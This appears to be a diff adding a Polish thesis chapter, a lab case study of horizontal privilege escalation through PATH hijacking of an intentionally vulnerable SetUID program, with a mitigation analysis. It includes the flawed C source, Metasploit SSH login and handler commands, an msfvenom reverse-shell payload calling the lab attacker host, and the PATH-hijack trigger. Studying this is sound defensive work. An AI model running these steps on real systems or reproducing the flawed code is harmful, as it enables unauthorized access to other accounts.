@@ -1,12 +1,317 @@
 \chapter{Studium przypadku 1: Eskalacja pozioma}\label{ch:cs1-pozioma}
 
 \section{Konfiguracja i architektura środowiska}\label{sec:cs1-srodowisko}
+Pierwsze studium przypadku analizuje \textbf{eskalację poziomą} (ang. \textit{horizontal privilege escalation}) -- przejście pomiędzy dwoma równorzędnymi, nieuprzywilejowanymi kontami użytkowników (\code{user1 -> user2}) na skutek nadużycia błędnie skonfigurowanego pliku wykonywalnego z bitem \code{SetUID}. W odróżnieniu od pozostałych wektorów (Rozdziały \ref{ch:cs2-pionowa}--\ref{ch:cs4-kernel}) scenariusz ten nie zmienia klasy przywilejów w systemie, lecz jedynie \textit{tożsamość} procesu. Celem eksperymentu jest wykazanie, że uzyskanie interaktywnej sesji na innym koncie użytkownika nie jest równoznaczne z przełamaniem ochrony systemowej bazy haseł.
+
+Środowisko testowe zbudowano w architekturze dwóch maszyn wirtualnych w hypervisorze VirtualBox, połączonych izolowaną siecią laboratoryjną (\code{NAT Network}, \code{10.10.10.0/24}). Maszyna atakująca to Kali Linux (\code{10.10.10.4}) z frameworkiem Metasploit, natomiast maszyną docelową jest serwer Ubuntu 24.04 LTS (\code{10.10.10.3}, nazwa hosta \code{target}) z jądrem \code{6.8.0-155-generic} (\code{x86\_64}). Na maszynie docelowej utrzymano trzy konta: administracyjne \code{osoadmin} (wykorzystane wyłącznie do przygotowania laboratorium) oraz dwa konta nieuprzywilejowane -- \code{user1} (\code{UID 1001}) jako kontrolowany punkt wejścia atakującego i \code{user2} (\code{UID 1002}) jako cel eskalacji. Żadne z kont użytkowych nie posiada uprawnień w \code{sudoers} ani nie należy do grupy \code{shadow}.
+
+\lead{Przygotowana podatność lokalna}
+Na maszynie docelowej umieszczono celowo podatny program pomocniczy \code{/usr/local/bin/netbackup}, którego właścicielem jest konto \code{user2} i który posiada ustawione bity \code{SetUID} oraz \code{SetGID} (prawa \code{6755}). Program -- symulujący launcher kopii zapasowych -- w pełni przyjmuje tożsamość właściciela, a następnie uruchamia pomocnika wywołując go \textbf{względną nazwą} (\code{backup-helper}), co prowadzi do przeszukania zmiennej \code{PATH} wywołującego. Szczegółową analizę przyczyny źródłowej przedstawiono w Sekcji \ref{sec:cs1-teoria-podatnosc}. Parametry środowiska zestawiono w Tabeli \ref{tab:cs1-srodowisko}.
+
+\vspace{-0.5em}
+\begin{table}[H]
+  \centering
+  \caption{Parametry środowiska testowego w Studium przypadku 1}\label{tab:cs1-srodowisko}
+  \tablefont
+  \renewcommand{\arraystretch}{0.88}
+  \begin{tabularx}{\linewidth}{L{4.0cm} Y}
+    \toprule
+    \hcell{Komponent} & \hcell{Konfiguracja i obserwowane parametry} \\
+    \midrule
+    System gospodarza (cel) & Ubuntu 24.04 LTS Server, jądro \code{6.8.0-155-generic} (\code{x86\_64}), VirtualBox \\
+    Maszyna atakująca & Kali Linux (\code{10.10.10.4}), Metasploit Framework \\
+    Sieć laboratoryjna & VirtualBox \code{NAT Network} \code{oso-lab}, \code{10.10.10.0/24} \\
+    Podatny komponent & \code{/usr/local/bin/netbackup} (prawa \code{6755}, właściciel \code{user2:user2}) \\
+    Konta użytkowników & \code{user1} (\code{UID 1001}) oraz \code{user2} (\code{UID 1002}); oba bez praw w \code{sudoers}, poza grupą \code{shadow} \\
+    Baza haseł \code{/etc/shadow} & Prawa \code{0640 root:shadow} \\
+    \bottomrule
+  \end{tabularx}
+\end{table}
+\vspace{-0.5em}
+
+Topologię środowiska oraz rozmieszczenie kluczowych komponentów przedstawiono na Rysunku \ref{fig:cs1-architecture}.
+
+\begin{figure}[H]
+  \centering
+  \resizebox{0.85\linewidth}{!}{%
+  \begin{tikzpicture}[
+    host/.style={draw, rounded corners, align=center, text width=3.7cm, minimum height=1.9cm, font=\footnotesize, fill=white}
+  ]
+    % Zewnetrzna ramka: siec NAT obejmujaca obie maszyny
+    \draw[rounded corners, thick, fill=black!4] (-2.4,-1.7) rectangle (9.0,2.1);
+    \node[anchor=north, font=\footnotesize\bfseries] at (3.3,1.95)
+      {VirtualBox NAT Network \textnormal{(\texttt{oso-lab}, \texttt{10.10.10.0/24})}};
+    % Maszyny wewnatrz sieci
+    \node[host] (kali) at (0,-0.1)   {\textbf{Kali Linux}\\(atakuj\k{a}cy)\\\texttt{10.10.10.4}\\Metasploit};
+    \node[host] (tgt)  at (6.6,-0.1) {\textbf{Ubuntu 24.04 (cel)}\\\texttt{target} --- \texttt{10.10.10.3}\\\texttt{user1} $\rightarrow$ \texttt{user2}};
+    \draw[<->, thick] (kali) -- (tgt) node[midway, above, font=\scriptsize] {SSH / Meterpreter};
+  \end{tikzpicture}}
+  \caption{Architektura środowiska testowego: maszyny Kali (atakująca) i Ubuntu 24.04 (cel) w izolowanej sieci NAT \texttt{oso-lab}.}\label{fig:cs1-architecture}
+\end{figure}
+
+Przed przystąpieniem do ataku zweryfikowano stan bazowy środowiska z perspektywy konta \code{user1}: potwierdzono jego nieuprzywilejowany kontekst (\code{UID 1001}, brak przynależności do grupy \code{shadow}), pełną czytelność publicznego pliku \code{/etc/passwd} oraz brak dostępu do pliku \code{/etc/shadow}. Zapis telemetrii bazowej przedstawiono w Listingu \ref{lst:cs1-host-baseline}.
+
+\noindent\begin{minipage}{\linewidth}
+\begin{lstlisting}[style=terminal, caption={Weryfikacja parametrów bazowych i uprawnień konta \texttt{user1} przed atakiem}, label={lst:cs1-host-baseline}]
+user1@target:~$ id
+uid=1001(user1) gid=1001(user1) groups=1001(user1),100(users)
+user1@target:~$ ls -l /etc/passwd /etc/shadow
+-rw-r--r-- 1 root root   1877 Dec  7 20:38 /etc/passwd
+-rw-r----- 1 root shadow 1168 Dec  7 20:38 /etc/shadow
+user1@target:~$ getent group shadow
+shadow:x:42:
+user1@target:~$ cat /etc/shadow
+cat: /etc/shadow: Permission denied
+\end{lstlisting}
+\end{minipage}
+
+\begin{figure}[H]
+  \centering
+  \includegraphics[width=0.82\linewidth]{images/cs1/2_baseline.png}
+  \caption{Stan bazowy konta \texttt{user1} przed atakiem --- publiczny \texttt{/etc/passwd} jest czytelny, lecz próba odczytu \texttt{/etc/shadow} kończy się błędem \texttt{Permission denied}.}\label{fig:cs1-baseline}
+\end{figure}
 
 \section{Charakterystyka wektora i analiza podatności}\label{sec:cs1-teoria-podatnosc}
+Analizowany wektor klasyfikowany jest w nomenklaturze CWE jako \code{CWE-426} (\textit{Untrusted Search Path}) oraz \code{CWE-427} (\textit{Uncontrolled Search Path Element}), a pośrednio także \code{CWE-250} (\textit{Execution with Unnecessary Privileges}) z racji nadmiarowego nadania plikowi bitów \code{SetUID}/\code{SetGID}. W klasyfikacji MITRE ATT\&CK odpowiada technice \code{T1574.007} (\textit{Hijack Execution Flow: Path Interception by PATH Environment Variable}).
+
+\lead{Mechanizm bitów SetUID/SetGID a tożsamość procesu}
+Podczas wywołania \code{execve(2)} jądro, napotykając na pliku wykonywalnym ustawiony bit \code{SetUID} (\code{4000}), ustawia efektywny identyfikator użytkownika procesu (\code{EUID}) na identyfikator \textit{właściciela pliku}, a nie użytkownika uruchamiającego; analogicznie bit \code{SetGID} (\code{2000}) wpływa na \code{EGID} \cite[execve(2)]{linux-man-pages}. W badanym przypadku właścicielem binarki \code{netbackup} jest \code{user2}, zatem dowolny użytkownik, który ją uruchomi, wykonuje jej kod z \code{EUID=1002}. Aby uzyskana sesja była w pełni spójna tożsamościowo, program dodatkowo wywołuje \code{setresuid()} oraz \code{setresgid()}, trwale przyjmując tożsamość konta \code{user2} (\code{RUID=EUID=1002}). Kod źródłowy podatnego programu przedstawiono w Listingu \ref{lst:cs1-vuln-source}.
+
+\noindent\begin{minipage}{\linewidth}
+\begin{lstlisting}[style=code, caption={Kod źródłowy podatnego programu \texttt{netbackup.c}}, label={lst:cs1-vuln-source}]
+#define _GNU_SOURCE
+#include <stdio.h>
+#include <stdlib.h>
+#include <unistd.h>
+
+int main(void) {
+    /* Pelne przyjecie tozsamosci wlasciciela pliku (user2) */
+    if (setresgid(getegid(), getegid(), getegid()) != 0) perror("setresgid");
+    if (setresuid(geteuid(), geteuid(), geteuid()) != 0) perror("setresuid");
+
+    printf("[netbackup] uruchamiam pomocnika kopii zapasowej...\n");
+
+    /* PODATNOSC: polecenie wywolane WZGLEDNA nazwa -> przeszukiwany $PATH */
+    int rc = system("backup-helper");
+
+    printf("[netbackup] pomocnik zakonczyl sie kodem %d\n", rc);
+    return 0;
+}
+\end{lstlisting}
+\end{minipage}
+
+\lead{Przyczyna źródłowa: wywołanie polecenia względną nazwą}
+Krytyczny błąd polega na przekazaniu do funkcji \code{system()} nazwy programu \code{backup-helper} \textbf{bez ścieżki bezwzględnej}. Funkcja \code{system()} uruchamia polecenie poprzez powłokę (\code{/bin/sh -c}), która rozwiązuje nazwę programu, przeszukując kolejno katalogi wymienione w zmiennej środowiskowej \code{PATH}. Proces potomny dziedziczy środowisko procesu wywołującego, a więc także zmienną \code{PATH} kontrolowaną przez \code{user1} \cite[execve(2)]{linux-man-pages}. Poprawna implementacja powinna albo odwoływać się do pełnej ścieżki (np. \code{/usr/sbin/backup-helper}), albo sanityzować środowisko przed uruchomieniem procesu potomnego.
+
+\lead{Warunek nadużycia}
+Ponieważ binarka wykonuje się z tożsamością \code{user2}, lecz rozwiązuje nazwę pomocnika według \code{PATH} należącego do \code{user1}, atakujący może umieścić we własnym katalogu plik o nazwie \code{backup-helper}, dopisać ten katalog na początku zmiennej \code{PATH} i uruchomić \code{netbackup}. W efekcie kod atakującego zostaje wykonany w kontekście konta \code{user2}, bez znajomości jego hasła. Jest to przykład eskalacji \textit{poziomej}: atakujący uzyskuje uprawnienia równorzędnego konta, nie podnosząc klasy przywilejów w systemie. Zgodnie z modelem przedstawionym w Rozdziale \ref{sec:model-klasyfikacja}, taki ruch nie znosi barier DAC chroniących \code{/etc/shadow}, może jednak stanowić krok pośredni w łańcuchu ataku, gdyby konto docelowe dysponowało dodatkowymi przywilejami. Mechanizm przejęcia ścieżki wyszukiwania oraz jego skutek dla ochrony bazy haseł zilustrowano na Rysunku \ref{fig:cs1-path-hijack}.
+
+\begin{figure}[H]
+  \centering
+  \resizebox{0.86\linewidth}{!}{%
+  \begin{tikzpicture}[
+    step/.style={draw, rounded corners, align=center, text width=8.0cm, minimum height=0.9cm, font=\footnotesize, fill=black!3},
+    atk/.style={draw, rounded corners, align=center, text width=8.0cm, minimum height=0.9cm, font=\footnotesize, fill=black!12}
+  ]
+    \node[step] (n1) at (0,0)    {\texttt{user1} ustawia \texttt{PATH=/tmp/.bh:\$PATH} i uruchamia \texttt{netbackup}};
+    \node[step] (n2) at (0,-1.5) {\texttt{netbackup} [SUID/SGID \texttt{user2}], \texttt{setresuid()} $\Rightarrow$ \texttt{EUID=1002 (user2)}};
+    \node[step] (n3) at (0,-3.0) {\texttt{system("backup-helper")} --- nazwa \textbf{wzgl\k{e}dna}, pow\l oka przeszukuje \texttt{\$PATH}};
+    \node[atk]  (n4) at (0,-4.5) {znaleziony jako pierwszy: \texttt{/tmp/.bh/backup-helper} (\l adunek atakuj\k{a}cego)};
+    \node[step] (n5) at (0,-6.0) {\l adunek wykonany jako \texttt{user2} $\rightarrow$ sesja Meterpreter (\texttt{user2})};
+    \node[atk]  (n6) at (0,-7.6) {\textbf{Mimo to:} \texttt{user2} poza grup\k{a} \texttt{shadow} $\Rightarrow$ \texttt{/etc/shadow}: \texttt{Permission denied}};
+    \draw[->, thick] (n1) -- (n2);
+    \draw[->, thick] (n2) -- (n3);
+    \draw[->, thick] (n3) -- (n4);
+    \draw[->, thick] (n4) -- (n5);
+    \draw[->, thick] (n5) -- (n6);
+  \end{tikzpicture}}
+  \caption{Mechanizm przejęcia ścieżki wyszukiwania (\textit{PATH hijacking}) prowadzący do eskalacji poziomej \texttt{user1} $\rightarrow$ \texttt{user2}, przy jednoczesnym utrzymaniu bariery DAC chroniącej \texttt{/etc/shadow}.}\label{fig:cs1-path-hijack}
+\end{figure}
 
 \section{Przebieg eksploatacji i eskalacja uprawnień}\label{sec:cs1-eksploatacja}
+Eksploatację przeprowadzono z wykorzystaniem frameworka Metasploit. Ponieważ gotowe moduły \code{exploit/linux/local/*} są dedykowane eskalacji \textit{pionowej} (do konta \code{root}), dla wektora poziomego opracowano scenariusz eksploatacji łączący zdalne pozyskanie sesji wstępnej, rekonesans lokalny oraz dostarczenie i wyzwolenie ładunku poprzez przejęcie ścieżki wyszukiwania.
+
+\lead{Przygotowanie podatnego komponentu}
+Podatny program skompilowano i zainstalowano na maszynie docelowej z prawami \code{SetUID}/\code{SetGID} należącymi do konta \code{user2} (Listing \ref{lst:cs1-prepare}). Obecność obu bitów potwierdza ciąg \code{-rwsr-sr-x} w wyniku polecenia \code{ls -l}.
+
+\noindent\begin{minipage}{\linewidth}
+\begin{lstlisting}[style=terminal, caption={Przygotowanie i uprawnienia podatnej binarki \texttt{netbackup} (konto administracyjne)}, label={lst:cs1-prepare}]
+osoadmin@target:~$ sudo gcc -Wall -Wextra -O2 -o /usr/local/bin/netbackup netbackup.c
+osoadmin@target:~$ sudo chown user2:user2 /usr/local/bin/netbackup
+osoadmin@target:~$ sudo chmod 6755 /usr/local/bin/netbackup
+osoadmin@target:~$ ls -l /usr/local/bin/netbackup
+-rwsr-sr-x 1 user2 user2 16312 Dec  7 20:43 /usr/local/bin/netbackup
+\end{lstlisting}
+\end{minipage}
+
+\lead{Krok 1: Pozyskanie sesji wstępnej jako \texttt{user1}}
+Zgodnie z modelem zagrożenia (Sekcja \ref{sec:cel-zakres-zalozenia}) punktem wyjścia jest kontrolowane konto o ograniczonych uprawnieniach. Zdalne wejście na konto \code{user1} zrealizowano modułem \code{auxiliary/scanner/ssh/ssh_login}, a uzyskaną powłokę podniesiono do sesji Meterpreter (Listing \ref{lst:cs1-foothold}).
+
+\noindent\begin{minipage}{\linewidth}
+\begin{lstlisting}[style=terminal, caption={Pozyskanie i podniesienie sesji wstępnej konta \texttt{user1}}, label={lst:cs1-foothold}]
+msf > use auxiliary/scanner/ssh/ssh_login
+msf auxiliary(scanner/ssh/ssh_login) > set RHOSTS 10.10.10.3
+msf auxiliary(scanner/ssh/ssh_login) > set USERNAME user1
+msf auxiliary(scanner/ssh/ssh_login) > set PASSWORD oso-user1-pass
+msf auxiliary(scanner/ssh/ssh_login) > run
+[+] 10.10.10.3:22 - Success: 'user1:oso-user1-pass' 'uid=1001(user1) ... Linux target 6.8.0-155-generic x86_64'
+[*] SSH session 1 opened (10.10.10.4 -> 10.10.10.3:22)
+msf auxiliary(scanner/ssh/ssh_login) > sessions -u 1
+[*] Meterpreter session 2 opened (10.10.10.4:4433 -> 10.10.10.3)
+\end{lstlisting}
+\end{minipage}
+
+\lead{Krok 2: Rekonesans plików SetUID/SetGID}
+Z poziomu sesji \code{user1} przeprowadzono enumerację plików z bitami specjalnymi. Wśród standardowych binarek systemowych (\code{sudo}, \code{passwd}, \code{unix\_chkpwd}) wyróżnia się \code{/usr/local/bin/netbackup} -- jedyny plik \code{SetUID}/\code{SetGID} w katalogu \code{/usr/local/bin}, którego właścicielem jest zwykłe konto użytkownika (\code{user2}), co czyni go naturalnym kandydatem na wektor eskalacji poziomej (Listing \ref{lst:cs1-recon}).
+
+\noindent\begin{minipage}{\linewidth}
+\begin{lstlisting}[style=terminal, caption={Rekonesans plików \texttt{SetUID}/\texttt{SetGID} z konta \texttt{user1} (fragment)}, label={lst:cs1-recon}]
+meterpreter > shell
+find / \( -perm -4000 -o -perm -2000 \) -type f 2>/dev/null
+/usr/bin/sudo
+/usr/bin/passwd
+/usr/bin/su
+/usr/sbin/unix_chkpwd
+/usr/lib/dbus-1.0/dbus-daemon-launch-helper
+/usr/local/bin/netbackup
+ls -l /usr/local/bin/netbackup
+-rwsr-sr-x 1 user2 user2 16312 Dec  7 20:43 /usr/local/bin/netbackup
+\end{lstlisting}
+\end{minipage}
+
+\lead{Krok 3: Dostarczenie ładunku i przejęcie ścieżki wyszukiwania}
+Na maszynie atakującej wygenerowano ładunek Meterpretera poleceniem:
+\begin{center}
+  \small\code{msfvenom -p linux/x64/meterpreter/reverse\_tcp LHOST=10.10.10.4 LPORT=4444 -f elf -o backup-helper}
+\end{center}
+\noindent Plik wynikowy nazwano \code{backup-helper} -- jest to dokładnie ta nazwa, której podatna binarka poszukuje w \code{PATH}. Ładunek przesłano na maszynę docelową do katalogu \code{/tmp/.bh/} (zapisywalnego dla \code{user1}) i uruchomiono nasłuch \code{exploit/multi/handler} jako zadanie w tle. Następnie z poziomu konta \code{user1} dopisano kontrolowany katalog na początek zmiennej \code{PATH} i wyzwolono podatną binarkę. Dzięki temu \code{netbackup}, działając z tożsamością \code{user2}, uruchomił podstawiony ładunek, co zaowocowało otwarciem sesji Meterpreter w kontekście konta \code{user2} (Listing \ref{lst:cs1-exploit-run}).
+
+\noindent\begin{minipage}{\linewidth}
+\begin{lstlisting}[style=terminal, caption={Wyzwolenie podatności przez przejęcie \texttt{PATH} i przechwycenie sesji \texttt{user2}}, label={lst:cs1-exploit-run}]
+msf exploit(multi/handler) > set PAYLOAD linux/x64/meterpreter/reverse_tcp
+msf exploit(multi/handler) > set LHOST 10.10.10.4
+msf exploit(multi/handler) > set LPORT 4444
+msf exploit(multi/handler) > exploit -j
+[*] Started reverse TCP handler on 10.10.10.4:4444
+
+# --- w sesji user1: podstawienie pomocnika i wyzwolenie binarki ---
+meterpreter > upload /home/kali/backup-helper /tmp/.bh/backup-helper
+meterpreter > shell
+export PATH=/tmp/.bh:$PATH
+setsid /usr/local/bin/netbackup >/dev/null 2>&1 &
+
+[*] Sending stage (3090404 bytes) to 10.10.10.3
+[*] Meterpreter session 3 opened (10.10.10.4:4444 -> 10.10.10.3:45582)
+msf exploit(multi/handler) > sessions -i 3
+meterpreter > getuid
+Server username: user2
+\end{lstlisting}
+\end{minipage}
+
+\begin{figure}[H]
+  \centering
+  \includegraphics[width=0.90\linewidth]{images/cs1/4_eskalacja.png}
+  \caption{Przechwycenie sesji w konsoli Metasploit --- otwarcie trzeciej sesji Meterpreter w kontekście konta \texttt{user2} (\texttt{getuid} potwierdza tożsamość).}\label{fig:cs1-eskalacja}
+\end{figure}
 
 \section{Analiza poeksploatacyjna}\label{sec:cs1-analiza-poeksploatacyjna}
+Po uzyskaniu sesji w kontekście konta \code{user2} przeprowadzono analizę stanu poeksploatacyjnego, powtarzając zestaw sprawdzeń z telemetrii bazowej (Listing \ref{lst:cs1-host-baseline}) w celu bezpośredniego porównania dostępu do systemowej bazy haseł przed i po eskalacji.
+
+\noindent\begin{minipage}{\linewidth}
+\begin{lstlisting}[style=terminal, caption={Weryfikacja tożsamości i dostępu do bazy haseł z poziomu konta \texttt{user2}}, label={lst:cs1-post-exploit}]
+meterpreter > getuid
+Server username: user2
+meterpreter > shell
+id
+uid=1002(user2) gid=1002(user2) groups=1002(user2),100(users),1001(user1)
+head -n 3 /etc/passwd
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+cat /etc/shadow
+cat: /etc/shadow: Permission denied
+\end{lstlisting}
+\end{minipage}
+
+\begin{figure}[H]
+  \centering
+  \includegraphics[width=0.90\linewidth]{images/cs1/5_puenta.png}
+  \caption{Stan po eskalacji --- mimo uzyskania sesji na koncie \texttt{user2}, plik \texttt{/etc/shadow} pozostaje niedostępny (\texttt{Permission denied}), identycznie jak w stanie bazowym.}\label{fig:cs1-puenta}
+\end{figure}
+
+\lead{1. Zmiana tożsamości bez zmiany klasy przywilejów}
+Polecenie \code{id} potwierdza zmianę kontekstu z \code{user1} (\code{UID 1001}) na \code{user2} (\code{UID 1002}). Warto odnotować, że proces zachował grupę dodatkową \code{user1(1001)} odziedziczoną po procesie wywołującym -- wywołania \code{setresuid()}/\code{setresgid()} modyfikują identyfikatory podstawowe, lecz nie usuwają grup dodatkowych. Kluczowe jest jednak to, że w żadnym zestawie grup nie pojawia się grupa \code{shadow}.
+
+\lead{2. Konfrontacja ze stanem bazowym (porównanie dostępu)}
+Bezpośrednie zestawienie stanu przed i po eskalacji (Tabela \ref{tab:cs1-porownanie}) wykazuje, że przejście \code{user1 -> user2} nie zmieniło w żaden sposób możliwości odczytu systemowej bazy haseł. Publiczny plik \code{/etc/passwd} (prawa \code{0644}) pozostaje czytelny dla obu kont, natomiast próba odczytu \code{/etc/shadow} w obu przypadkach kończy się błędem \code{Permission denied}, egzekwowanym przez uznaniową kontrolę dostępu (DAC) na podstawie praw \code{0640 root:shadow}.
+
+\begin{table}[H]
+  \centering
+  \caption{Porównanie dostępu do systemowej bazy haseł przed i po eskalacji poziomej}\label{tab:cs1-porownanie}
+  \tablefont
+  \begin{tabularx}{\linewidth}{L{4.6cm} L{3.2cm} Y}
+    \toprule
+    \hcell{Zasób (prawa)} & \hcell{\code{user1} (przed)} & \hcell{\code{user2} (po)} \\
+    \midrule
+    \code{/etc/passwd} (\code{0644 root:root}) & odczyt dozwolony & odczyt dozwolony \\
+    \code{/etc/shadow} (\code{0640 root:shadow}) & \code{Permission denied} & \code{Permission denied} \\
+    Przynależność do grupy \code{shadow} & nie & nie \\
+    \bottomrule
+  \end{tabularx}
+\end{table}
+
+\lead{3. Dlaczego sesja systemowa nie oznacza dostępu do skrótów haseł}
+Uzyskanie interaktywnej sesji na koncie \code{user2} jest przykładem sytuacji, w której atakujący zdobywa \textit{powłokę} w kontekście innego użytkownika, lecz nie zdobywa \textit{uprawnień} wykraczających poza te, które posiada przejęte konto. Ochrona pliku \code{/etc/shadow} opiera się na modelu DAC: odczyt jest dozwolony wyłącznie właścicielowi (\code{root}) oraz członkom grupy \code{shadow}. Konto \code{user2}, podobnie jak \code{user1}, nie spełnia żadnego z tych warunków, zatem sprawdzenie uprawnień w warstwie VFS jądra kończy się odmową niezależnie od tego, że proces działa w ramach ,,sesji systemowej''. Jest to fundamentalna różnica w stosunku do eskalacji \textit{pionowej} (Rozdział \ref{ch:cs2-pionowa}), w której uzyskanie kontekstu \code{EUID=0} znosi standardowe kontrole DAC i bezpośrednio odsłania skróty haseł.
+
+\lead{4. Znaczenie wektora w łańcuchu ataku}
+Choć w analizowanym scenariuszu eskalacja pozioma nie naruszyła poufności bazy haseł, jej wpływ na bezpieczeństwo nie jest zerowy. Przejęcie konta \code{user2} daje dostęp do wszystkich zasobów tego użytkownika (jego plików, procesów i uprawnień grupowych). W realnym łańcuchu ataku ruch poziomy jest typowo krokiem pośrednim: gdyby konto docelowe należało do grupy uprzywilejowanej (np. \code{shadow}, \code{docker}, \code{sudo}), przechowywało klucze lub dane uwierzytelniające albo było podatne na odrębny wektor eskalacji pionowej, przejęcie go stanowiłoby odskocznię do pełnej kompromitacji systemu.
 
 \section{Mitygacja podatności i weryfikacja zabezpieczeń}\label{sec:cs1-mitygacja}
+Zgodnie z warstwowym modelem obrony przestrzeni użytkownika (Sekcja \ref{sec:mechanizmy-obronne}), podstawową mitygacją analizowanego wektora jest egzekwowanie zasady najmniejszych uprawnień poprzez eliminację zbędnych bitów \code{SetUID}/\code{SetGID}. W badanym środowisku poprawkę zastosowano poleceniem \code{chmod -s}, usuwającym oba bity z pliku \code{netbackup}.
 
+\lead{Weryfikacja skuteczności: powtórzenie próby ataku}
+Po zastosowaniu mitygacji powtórzono identyczny scenariusz przejęcia ścieżki wyszukiwania. Mimo że podmiana zmiennej \code{PATH} nadal jest możliwa (nie była ona łatanym elementem), brak bitu \code{SetUID} powoduje, że binarka wykonuje się z uprawnieniami wywołującego. W rezultacie podstawiony pomocnik uruchamia się jako \code{user1} (\code{UID 1001}), a nie \code{user2} -- przejście między kontami nie następuje, a wektor eskalacji poziomej zostaje zamknięty (Listing \ref{lst:cs1-mitigation}).
+
+\noindent\begin{minipage}{\linewidth}
+\begin{lstlisting}[style=terminal, caption={Zastosowanie mitygacji i powtórna, nieskuteczna próba eskalacji}, label={lst:cs1-mitigation}]
+osoadmin@target:~$ sudo chmod -s /usr/local/bin/netbackup
+osoadmin@target:~$ ls -l /usr/local/bin/netbackup
+-rwxr-xr-x 1 user2 user2 16312 Dec  7 20:43 /usr/local/bin/netbackup
+osoadmin@target:~$ sudo -u user1 bash -c 'export PATH=/tmp/.hj:$PATH; /usr/local/bin/netbackup'
+[netbackup] uruchamiam pomocnika kopii zapasowej...
+[hijack] dziala jako: uid=1001(user1) gid=1001(user1) groups=1001(user1),100(users)
+[netbackup] pomocnik zakonczyl sie kodem 0
+\end{lstlisting}
+\end{minipage}
+
+\begin{figure}[H]
+  \centering
+  \includegraphics[width=0.90\linewidth]{images/cs1/6_mitygacja.png}
+  \caption{Weryfikacja mitygacji --- po usunięciu bitów \texttt{SetUID}/\texttt{SetGID} ten sam atak wykonuje się już jako \texttt{user1} (\texttt{uid=1001}), a przejście do \texttt{user2} nie następuje.}\label{fig:cs1-mitygacja}
+\end{figure}
+
+\lead{Usunięcie przyczyny źródłowej i zalecenia dodatkowe}
+Usunięcie bitu \code{SetUID} jest poprawką minimalną, demonstrującą zamknięcie wektora. Pełna eliminacja przyczyny źródłowej wymaga ponadto:
+\begin{itemize}
+    \item wywoływania programów pomocniczych wyłącznie przez \textbf{ścieżkę bezwzględną} (np. \code{/usr/sbin/backup-helper}) oraz czyszczenia środowiska (\code{PATH}, \code{IFS}) przed uruchomieniem procesów potomnych w programach uprzywilejowanych;
+    \item rezygnacji z bitów \code{SetUID}/\code{SetGID} wszędzie tam, gdzie podniesienie uprawnień nie jest niezbędne;
+    \item montowania katalogów zapisywalnych przez użytkowników (\code{/tmp}, \code{/home}) z opcjami \code{nosuid}, \code{nodev} oraz \code{noexec};
+    \item okresowego audytu plików z bitami specjalnymi (\code{find / \textbackslash( -perm -4000 -o -perm -2000 \textbackslash)}).
+\end{itemize}
+Zestawienie przetestowanego mechanizmu obronnego przedstawiono w Tabeli \ref{tab:cs1-mitygacje}.
+
+\begin{table}[H]
+  \centering
+  \caption{Mechanizm mitygujący wektor eskalacji poziomej przez przejęcie ścieżki}\label{tab:cs1-mitygacje}
+  \tablefont
+  \begin{tabularx}{\linewidth}{L{3.6cm} L{2.8cm} Y}
+    \toprule
+    \hcell{Mechanizm obronny} & \hcell{Warstwa} & \hcell{Efekt i uwagi wdrożeniowe} \\
+    \midrule
+    Usunięcie bitów \code{SetUID}/\code{SetGID} (\code{chmod -s}) & Przestrzeń użytkownika (DAC) & Binarka wykonuje się z uprawnieniami wywołującego; brak przejścia \code{user1 -> user2} \\
+    Ścieżka bezwzględna + sanityzacja \code{PATH} & Aplikacja & Usuwa przyczynę źródłową (\code{CWE-426}/\code{427}); odporne na podmianę środowiska \\
+    Montowanie \code{nosuid}/\code{noexec} & System plików & Unieważnia bity \code{SetUID} i wykonywanie ładunków z katalogów użytkownika \\
+    Audyt plików \code{SetUID}/\code{SetGID} & Monitoring & Wykrywa nieautoryzowane pliki uprzywilejowane poza standardowym zbiorem \\
+    \bottomrule
+  \end{tabularx}
+\end{table}
